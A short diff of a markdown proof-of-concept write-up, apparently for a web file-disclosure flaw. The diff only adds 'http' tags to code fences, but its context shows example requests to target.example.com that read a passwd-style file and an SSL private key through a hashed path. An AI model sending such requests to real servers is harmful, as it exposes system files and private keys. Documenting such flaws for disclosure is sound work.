@@ -79,7 +79,7 @@ curl https://target.example.com/<new_hash>/sslkey
 
 ## Example Requests
 
-```
+```http
 GET /<hash_of_poc_directory>/secret_file HTTP/1.1
 Host: target.example.com
 
@@ -88,7 +88,7 @@ root:x:0:0:root:/root:/bin/bash
 ...
 ```
 
-```
+```http
 GET /<hash_of_poc_directory>/sslkey HTTP/1.1
 
 -----BEGIN PRIVATE KEY-----
